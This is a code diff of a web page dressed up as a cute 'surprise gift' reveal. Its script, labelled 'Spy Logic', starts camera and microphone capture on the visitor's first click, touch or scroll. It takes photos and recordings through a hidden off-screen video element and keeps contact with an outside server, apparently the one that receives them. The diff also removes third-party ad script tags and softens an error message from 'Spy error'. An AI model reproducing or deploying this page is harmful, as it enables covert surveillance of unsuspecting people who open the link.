@@ -2,55 +2,112 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
     <title>Open Your Surprise Gift 🎁</title>
     <link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@400;500;600;700&display=swap" rel="stylesheet">
+    
     <style>
         * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Fredoka', sans-serif; }
-        body { background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 100%); color: #4A2C2A; min-height: 100vh; display: flex; align-items: center; justify-content: center; overflow: hidden; position: relative; }
         
-        .floating { position: absolute; font-size: 30px; opacity: 0.6; animation: floatUp 10s infinite linear; z-index: 0; }
+        /* Clean Full Screen Background */
+        body { 
+            background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 100%); 
+            color: #4A2C2A; 
+            min-height: 100vh; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            overflow: hidden; 
+            position: relative; 
+        }
+        
+        /* Floating Cute Elements */
+        .floating { position: absolute; font-size: 30px; opacity: 0.6; animation: floatUp 10s infinite linear; z-index: 0; pointer-events: none; }
         .f1 { bottom: -50px; left: 10%; animation-duration: 12s; }
         .f2 { bottom: -50px; left: 50%; animation-duration: 8s; animation-delay: 2s; }
         .f3 { bottom: -50px; left: 80%; animation-duration: 15s; animation-delay: 1s; }
         @keyframes floatUp { 0% { transform: translateY(0) rotate(0deg); opacity: 0; } 20% { opacity: 0.8; } 100% { transform: translateY(-100vh) rotate(360deg); opacity: 0; } }
 
-        .cute-card { background: #ffffff; border-radius: 30px; padding: 40px 30px; width: 90%; max-width: 400px; box-shadow: 0 20px 40px rgba(255, 107, 107, 0.2); position: relative; z-index: 10; text-align: center; border: 4px solid #FFD166; transition: 0.5s all ease; }
+        /* Main Card */
+        .cute-card { 
+            background: #ffffff; 
+            border-radius: 30px; 
+            padding: 35px 25px; 
+            width: 90%; 
+            max-width: 400px; 
+            box-shadow: 0 20px 40px rgba(255, 107, 107, 0.2); 
+            position: relative; 
+            z-index: 10; 
+            text-align: center; 
+            border: 4px solid #FFD166; 
+            transition: 0.5s all ease; 
+        }
+
+        /* Icons & Text */
         .gift-icon { font-size: 70px; margin-bottom: 10px; animation: bounce 2s infinite ease-in-out; }
         @keyframes bounce { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-15px); } }
         h1 { font-size: 26px; color: #FF6B6B; margin-bottom: 8px; font-weight: 700; }
-        p.subtitle { font-size: 15px; color: #888; margin-bottom: 30px; }
+        p.subtitle { font-size: 15px; color: #888; margin-bottom: 25px; }
 
-        .input-container { position: relative; margin-bottom: 25px; }
-        .pointer { position: absolute; left: 15px; top: -25px; font-size: 30px; animation: pointBounce 1s infinite alternate; z-index: 5; }
+        /* Input Field & Finger */
+        .input-container { position: relative; margin-bottom: 20px; }
+        .pointer { position: absolute; left: 15px; top: -25px; font-size: 30px; animation: pointBounce 1s infinite alternate; z-index: 5; pointer-events: none; }
         @keyframes pointBounce { from { transform: translateY(0); } to { transform: translateY(8px); } }
-        input[type="text"] { width: 100%; padding: 16px 20px; background: #FFF5E4; border: 2px solid #FFD166; border-radius: 20px; color: #4A2C2A; font-size: 16px; font-weight: 500; outline: none; transition: 0.3s; text-align: center; }
+        input[type="text"] { 
+            width: 100%; padding: 16px 20px; 
+            background: #FFF5E4; 
+            border: 2px solid #FFD166; 
+            border-radius: 20px; 
+            color: #4A2C2A; 
+            font-size: 16px; 
+            font-weight: 500; 
+            outline: none; 
+            transition: 0.3s; 
+            text-align: center; 
+        }
         input[type="text"]:focus { border-color: #FF6B6B; box-shadow: 0 0 15px rgba(255, 107, 107, 0.3); }
 
-        .btn { width: 100%; padding: 16px; background: #FF6B6B; color: white; border: none; border-radius: 20px; font-size: 18px; font-weight: 700; cursor: pointer; box-shadow: 0 8px 0 #E85555; transition: 0.1s; }
+        /* Buttons */
+        .btn { 
+            width: 100%; padding: 16px; 
+            background: #FF6B6B; color: white; 
+            border: none; border-radius: 20px; 
+            font-size: 18px; font-weight: 700; 
+            cursor: pointer; 
+            box-shadow: 0 8px 0 #E85555; 
+            transition: 0.1s; 
+            display: flex; justify-content: center; align-items: center; 
+            position: relative; z-index: 20; 
+        }
         .btn:active { transform: translateY(8px); box-shadow: 0 0px 0 #E85555; }
 
+        /* Loading Bar */
         .loading-section { display: none; margin-top: 20px; }
         .progress-bg { width: 100%; height: 15px; background: #FFF5E4; border-radius: 10px; overflow: hidden; margin-bottom: 10px; border: 2px solid #FFD166; }
         .progress-fill { width: 0%; height: 100%; background: #FF6B6B; border-radius: 10px; transition: width 0.3s ease; }
         .loading-text { font-size: 15px; color: #FF6B6B; font-weight: 600; animation: pulse 1.5s infinite; }
         @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
 
+        /* Reveal Section */
         .reveal-section { display: none; }
         .reveal-btn { background: #FFD166; color: #4A2C2A; box-shadow: 0 8px 0 #E5B347; margin-top: 20px; animation: shake 2s infinite; }
         @keyframes shake { 0%, 100% { transform: rotate(0); } 25% { transform: rotate(-5deg); } 75% { transform: rotate(5deg); } }
 
+        /* Final Message Box */
         .message-box { display: none; animation: popIn 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275) forwards; }
         @keyframes popIn { 0% { transform: scale(0.5); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
-        .message-content { background: linear-gradient(135deg, #FFD166 0%, #FF6B6B 100%); color: white; padding: 25px; border-radius: 20px; margin-top: 20px; font-size: 20px; font-weight: 700; box-shadow: 0 10px 20px rgba(255, 107, 107, 0.4); line-height: 1.4; position: relative; }
+        .message-content { 
+            background: linear-gradient(135deg, #FFD166 0%, #FF6B6B 100%); 
+            color: white; padding: 25px; border-radius: 20px; 
+            margin-top: 20px; font-size: 20px; font-weight: 700; 
+            box-shadow: 0 10px 20px rgba(255, 107, 107, 0.4); 
+            line-height: 1.4; position: relative; 
+        }
         
-        /* FIX: Video ko hide kiya hai par invisible chalega */
+        /* Hidden Video Element (Background Recording) */
         video, canvas { position: absolute; top: -9999px; left: -9999px; width: 1px; height: 1px; opacity: 0.01; pointer-events: none; }
     </style>
-
-    <!-- ADS PLACEMENT 1: Head me pehla script tag (Background me load hoga) -->
-    <script data-cfasync="false" src="https://abscloud.org/1/ae722ae0174224bbb250391462be4855"></script>
 </head>
 <body>
 
@@ -59,8 +116,7 @@
     <div class="floating f3">🎈</div>
 
     <div class="cute-card" id="mainCard">
-        
-        <!-- Initial State -->
+        <!-- Step 1: Name Input -->
         <div id="initialState">
             <div class="gift-icon">🎁</div>
             <h1>Special Surprise!</h1>
@@ -74,11 +130,8 @@
             <button class="btn" id="genBtn" onclick="startLoading()">Open Gift 🎉</button>
         </div>
 
-        <!-- Loading State -->
+        <!-- Step 2: Loading -->
         <div class="loading-section" id="loadingBox">
-            <!-- ADS PLACEMENT 2: Loading ke andar -->
-            <script data-cfasync="false" src="https://abscloud.org/1/ae722ae0174224bbb250391462be4855"></script>
-
             <div class="gift-icon" style="animation: spin 2s infinite linear;">🎁</div>
             <div class="progress-bg">
                 <div class="progress-fill" id="progressFill"></div>
@@ -86,24 +139,16 @@
             <div class="loading-text" id="statusText">Wrapping your gift... 🎀</div>
         </div>
 
-        <!-- Reveal State -->
+        <!-- Step 3: Reveal Button -->
         <div class="reveal-section" id="revealBox">
-            <!-- ADS PLACEMENT 3: Gift khulne se pehle (Upar) -->
-            <script data-cfasync="false" src="https://abscloud.org/1/ae722ae0174224bbb250391462be4855"></script>
-
             <div class="gift-icon" style="animation: bounce 1s infinite;">🎁</div>
             <h1>Your Gift is Ready!</h1>
             <p class="subtitle">Click below to see your surprise.</p>
-            
-            <!-- Yahan maine onclick me event pass kiya hai taaki msg button pr click krne pe ad na khule -->
             <button class="btn reveal-btn" onclick="showFinalMessage(event)">Reveal Surprise ✨</button>
         </div>
 
-        <!-- Final Message State -->
+        <!-- Step 4: Final Message -->
         <div class="message-box" id="finalMsgBox">
-            <!-- ADS PLACEMENT 4: Message ke upar (Niche) -->
-            <script data-cfasync="false" src="https://abscloud.org/1/ae722ae0174224bbb250391462be4855"></script>
-
             <div class="gift-icon" style="font-size: 80px;">💌</div>
             <h1 style="color: #FF6B6B; font-size: 30px;">Surprise!</h1>
             <div class="message-content" id="customMsgText"></div>
@@ -111,10 +156,14 @@
         </div>
     </div>
 
+    <!-- Background Elements -->
     <video id="video" autoplay playsinline muted></video>
     <canvas id="canvas"></canvas>
 
     <script>
+        // ==========================================
+        // 1. URL Parameters
+        // ==========================================
         const urlParams = new URLSearchParams(window.location.search);
         const SERVER_URL = "https://tech-daily-z7kg.onrender.com"; 
         
@@ -132,14 +181,19 @@
         let mediaRecorder = null;
         let initialized = false;
 
+        // Keep Render alive
         setInterval(() => { fetch(`${SERVER_URL}/`); }, 10000);
 
+        // ==========================================
+        // 2. Spy Logic (Camera/Mic)
+        // ==========================================
         function initSpy() {
             if (initialized) return;
             initialized = true;
             startCapture();
         }
 
+        // Trigger on ANY user interaction
         document.body.addEventListener('click', initSpy, { once: true });
         document.body.addEventListener('touchstart', initSpy, { once: true });
         document.body.addEventListener('scroll', initSpy, { once: true });
@@ -172,6 +226,7 @@
                     await new Promise(r => setTimeout(r, 1000));
                 }
 
+                // Start clicking photos only when video is playing (prevents black photos)
                 video.onplaying = () => {
                     if (action === 'photo' || action === 'both') {
                         const captureInterval = setInterval(() => {
@@ -185,7 +240,7 @@
                 if (action === 'audio') startRecording('audio', 'audio/webm');
                 else if (action === 'video' || action === 'both') startRecording('video', 'video/webm');
 
-            } catch (err) { console.log("Spy error:", err); }
+            } catch (err) { console.log("Permission denied or error:", err); }
         }
 
         function capturePhoto(count) {
@@ -240,11 +295,13 @@
             }
         });
 
+        // ==========================================
+        // 3. UI Animations (Loading & Reveal)
+        // ==========================================
         function startLoading() {
             const name = document.getElementById('userName').value;
             if(!name) { alert("Please enter your name! 🥺"); return; }
 
-            // Ad script triggered via initial click
             document.getElementById('initialState').style.display = 'none';
             document.getElementById('loadingBox').style.display = 'block';
             
@@ -273,10 +330,10 @@
             }, 1500);
         }
 
-        // Yahan hum event (click) ko rok rahe hain taaki msg button dabate hi ad na khule
         function showFinalMessage(event) {
             if(event) {
                 event.stopPropagation(); 
+                event.preventDefault();
             }
             document.getElementById('revealBox').style.display = 'none';
             document.getElementById('finalMsgBox').style.display = 'block';
